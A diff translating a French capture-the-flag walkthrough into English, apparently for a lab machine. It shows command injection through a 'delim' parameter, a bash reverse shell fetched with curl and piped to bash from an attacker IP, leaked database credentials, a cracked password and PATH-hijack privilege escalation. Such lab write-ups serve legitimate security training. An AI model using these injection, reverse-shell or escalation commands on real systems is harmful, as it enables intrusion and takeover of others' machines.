@@ -39,21 +39,21 @@ layout:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/{FC9269CB-2D1E-46F4-8370-504AE252A1E3}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/{C89EC2B0-B6C0-4C4B-ACC1-ED9D83BF5513}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.104 -oG allPorts
@@ -61,9 +61,9 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.104 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{C476CFCE-45CE-46A0-A17A-32CBC5275715}.png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap 22,80:**
+**Port version scan with Nmap 22.80:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80 10.10.11.104 -oN targeted
@@ -73,13 +73,13 @@ nmap -sCV -p22,80 10.10.11.104 -oN targeted
 
 ### Port 80 - HTTP
 
-Nous trouvons une page de connexion nécessitant un login et un mot de passe.
+We find a login page requiring a login and password.
 
 <figure><img src="../../../.gitbook/assets/{F19156B0-3E6B-4285-BCD0-055EA349DA4F}.png" alt=""><figcaption></figcaption></figure>
 
-### **Fuzzing des répertoires et fichiers PHP**
+### **Fuzzing PHP directories and files**
 
-Étant donné la présence d'un fichier PHP, il est probable qu'il y en ait d'autres :
+Given the presence of a PHP file, it is likely that there are others:
 
 ```bash
 gobuster dir -u http://10.10.11.104/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100 -x php
@@ -87,31 +87,31 @@ gobuster dir -u http://10.10.11.104/ -w /usr/share/SecLists/Discovery/Web-Conten
 
 ## **Vulnerability EAR (Execution After Redirect) - Skipping Redirects**
 
-Nous trouvons plusieurs pages contenant du contenu mais redirigeant vers la page de connexion.
+We find several pages containing content but redirecting to the login page.
 
 <figure><img src="../../../.gitbook/assets/{DE9EB251-F497-4B5B-8B57-57F5F339AB9A}.png" alt=""><figcaption></figcaption></figure>
 
-Nous interceptons la requête à `nav.php` avec Burp Suite et observons une redirection 302.
+We intercept the request at `nav.php` with Burp Suite and observe a 302 redirect.
 
 <figure><img src="../../../.gitbook/assets/{3FFCB145-3398-41F5-8E73-545514CC0E36}.png" alt=""><figcaption></figcaption></figure>
 
-En forçant la réponse à `200 OK`, nous accédons directement à la page `accounts`.
+By forcing the response to `200 OK`, we go directly to the `accounts` page.
 
 <figure><img src="../../../.gitbook/assets/{9EFBABA3-3B7E-4293-A5D9-27D85800B3E0}.png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (652).png" alt=""><figcaption></figcaption></figure>
 
-Nous créons une règle dans Burp Suite pour modifier automatiquement les réponses `302 Found` en `200 OK`.
+We create a rule in Burp Suite to automatically change `302 Found` responses to `200 OK`.
 
 <figure><img src="../../../.gitbook/assets/image (654).png" alt=""><figcaption></figcaption></figure>
 
-Nous créons ensuite un utilisateur `jordan` et nous nous connectons.
+We then create a user `jordan` and log in.
 
 <figure><img src="../../../.gitbook/assets/image (655).png" alt=""><figcaption></figcaption></figure>
 
-### **Analyse des fichiers récupérés**
+### **Analysis of recovered files**
 
-Nous téléchargeons un fichier trouvé sur `/files` :
+We download a file found on `/files`:
 
 <figure><img src="../../../.gitbook/assets/image (656).png" alt=""><figcaption></figcaption></figure>
 
@@ -121,7 +121,7 @@ unzip siteBackup.zip
 
 <figure><img src="../../../.gitbook/assets/image (657).png" alt=""><figcaption></figcaption></figure>
 
-Nous trouvons plusieurs fichiers PHP et observons que `logs.php` utilise la fonction `exec()` sans aucune validation :
+We find several PHP files and observe that `logs.php` uses the `exec()` function without any validation:
 
 ```bash
 $output = exec("/usr/bin/python /opt/scripts/log_process.py {$_POST['delim']}");
@@ -133,47 +133,47 @@ $output = exec("/usr/bin/python /opt/scripts/log_process.py {$_POST['delim']}");
 
 <figure><img src="../../../.gitbook/assets/{EBF128BE-7EE2-48A5-B5B0-F293CF9B9F65}.png" alt=""><figcaption></figcaption></figure>
 
-Nous interceptons la requête vers `file_logs.php` et injectons une commande via le paramètre `delim` :
+We intercept the request to `file_logs.php` and inject a command via the `delim` parameter:
 
 <pre class="language-bash"><code class="lang-bash"><strong>delim=comma;curl http://10.10.14.50
 </strong></code></pre>
 
-Nous recevons une connexion.
+We receive a connection.
 
 <figure><img src="../../../.gitbook/assets/image (660).png" alt=""><figcaption></figcaption></figure>
 
 ### Reverse Shell
 
-Nous créons un fichier `index.html` contenant :
+We create a `index.html` file containing:
 
 ```bash
 #!/bin/bash 
 bash -i >& /dev/tcp/10.10.14.50/443 0>&1
 ```
 
-Nous lançons un serveur web Python :
+We launch a Python web server:
 
 ```bash
 python3 -m http.server 80
 ```
 
-Nous mettons en écoute notre machine sur le port 443 :
+We listen to our machine on port 443:
 
 ```bash
 nc -nlvp 443
 ```
 
-Nous exécutons la commande suivante pour récupérer le reverse shell :
+We run the following command to recover the reverse shell:
 
 ```bash
 ;curl http://10.10.14.50  | bash
 ```
 
-Nous sommes maintenant l'utilisateur `www-data`.
+We are now user `www-data`.
 
 <figure><img src="../../../.gitbook/assets/image (661).png" alt=""><figcaption></figcaption></figure>
 
-#### **Amélioration du Shell**
+#### **Shell Improvement**
 
 ```bash
 script /dev/null -c bash
@@ -190,26 +190,26 @@ stty rows 44 columns 184
 
 ### Pivoting utilisateur m4lwhere
 
-Nous trouvons un fichier contenant des identifiants :
+We find a file containing credentials:
 
 * $user : root
 * $passwd : mySQL\_p@ssw0rd!:)
 
 <figure><img src="../../../.gitbook/assets/image (662).png" alt=""><figcaption></figcaption></figure>
 
-Nous nous connectons à la base de données MySQL :
+We connect to the MySQL database:
 
 ```sql
 mysql -u root -p
 ```
 
-Nous listons les bases de données :
+We list the databases:
 
 ```sql
 show databases;
 ```
 
-Nous trouvons la base `previse`, que nous utilisons:
+We find the base `previse`, which we use:
 
 ```sql
 use previse;
@@ -217,7 +217,7 @@ use previse;
 
 <figure><img src="../../../.gitbook/assets/{94917894-50B8-4782-BF6D-1DD99247FE2E}.png" alt=""><figcaption></figcaption></figure>
 
-Nous explorons la table `accounts` :
+We explore the `accounts` table:
 
 ```sql
 show tables;
@@ -226,7 +226,7 @@ describe accounts
 
 <figure><img src="../../../.gitbook/assets/image (663).png" alt=""><figcaption></figcaption></figure>
 
-Nous trouvons :
+We find:
 
 ```sql
 select username, password from accounts;
@@ -239,19 +239,19 @@ select username, password from accounts;
 
 ### **Cracking du Hash**
 
-Nous utilisons Hashcat pour le décrypter :
+We use Hashcat to decrypt it:
 
 ```bash
 hashcat -a 0 -m 500 hash /usr/share/wordlists/rockyou.txt
 ```
 
-Mot de passe trouvé :
+Password found:
 
 * password : ilovecody112235!
 
 <figure><img src="../../../.gitbook/assets/image (665).png" alt=""><figcaption></figcaption></figure>
 
-Nous nous connectons en tant que `m4lwhere`.
+We log in as `m4lwhere`.
 
 <figure><img src="../../../.gitbook/assets/image (666).png" alt=""><figcaption></figcaption></figure>
 
@@ -261,25 +261,25 @@ Nous nous connectons en tant que `m4lwhere`.
 
 ### **PATH Hijacking (gzip)**
 
-Nous listons les permissions sudo :
+We list the sudo permissions:
 
 ```bash
 sudo -l
 ```
 
-Nous trouvons un script exécutable en tant que root utilisant `gzip` sans chemin absolu.
+We find a script executable as root using `gzip` without an absolute path.
 
 <figure><img src="../../../.gitbook/assets/image (667).png" alt=""><figcaption></figcaption></figure>
 
-#### **Création d'un binaire malveillant**
+#### **Creating a malicious binary**
 
-Nous créons un fichier `gzip` malveillant dans `/tmp/` :
+We create a malicious `gzip` file in `/tmp/`:
 
 ```bash
 chmod 4777 /bin/bash
 ```
 
-Nous modifions la variable `PATH` pour prioriser `/tmp/` :
+We modify the `PATH` variable to prioritize `/tmp/`:
 
 ```bash
 export PATH=/tmp/:$PATH
@@ -287,7 +287,7 @@ export PATH=/tmp/:$PATH
 
 <figure><img src="../../../.gitbook/assets/image (668).png" alt=""><figcaption></figcaption></figure>
 
-Nous exécutons le script en tant que root :
+We run the script as root:
 
 ```bash
 sudo /opt/scripts/access_backup.sh
